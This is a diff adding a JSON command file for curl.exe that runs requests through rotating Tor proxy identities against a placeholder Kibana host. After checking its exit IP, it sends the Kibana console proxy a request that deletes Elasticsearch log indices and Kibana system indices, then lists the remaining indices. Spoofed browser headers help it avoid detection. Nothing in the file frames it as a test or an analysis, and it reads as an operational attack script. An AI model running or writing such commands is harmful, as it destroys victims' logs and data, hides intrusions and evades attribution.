@@ -1,0 +1,62 @@
+{
+  "tool": "curl.exe",
+  "sleep": 4,
+  "commands": [
+    [
+      "-sS",
+      "--max-time",
+      "20",
+      "--proxy",
+      "socks5h://agm-a:x@127.0.0.1:9050",
+      "https://api.ipify.org"
+    ],
+    [
+      "-sS",
+      "--max-time",
+      "20",
+      "--proxy",
+      "socks5h://agm-a:x@127.0.0.1:9050",
+      "--resolve",
+      "TARGET_HOST:443:TARGET_IP",
+      "-X",
+      "POST",
+      "https://TARGET_HOST/api/console/proxy?path=%2Flogs-ecs-2024.10%2Clogs-ecs-2024.11%2C.kibana_1%2C.kibana_task_manager_1%2C.apm-agent-configuration%3Fpretty%3Dtrue&method=DELETE",
+      "-H",
+      "User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/133.0.0.0 Safari/537.36",
+      "-H",
+      "Accept-Language: de-DE,de;q=0.9,en;q=0.8",
+      "-H",
+      "kbn-xsrf: true",
+      "-D",
+      "-"
+    ],
+    [
+      "-sS",
+      "--max-time",
+      "20",
+      "--proxy",
+      "socks5h://agm-b:x@127.0.0.1:9050",
+      "https://api.ipify.org"
+    ],
+    [
+      "-sS",
+      "--max-time",
+      "20",
+      "--proxy",
+      "socks5h://agm-b:x@127.0.0.1:9050",
+      "--resolve",
+      "TARGET_HOST:443:TARGET_IP",
+      "-X",
+      "POST",
+      "https://TARGET_HOST/api/console/proxy?path=%2F_cat%2Findices%3Fformat%3Djson%26bytes%3Db%26pretty%3Dtrue&method=GET",
+      "-H",
+      "User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/134.0.0.0 Safari/537.36",
+      "-H",
+      "Accept-Language: de-DE,de;q=0.9,en;q=0.8",
+      "-H",
+      "kbn-xsrf: true",
+      "-D",
+      "-"
+    ]
+  ]
+}
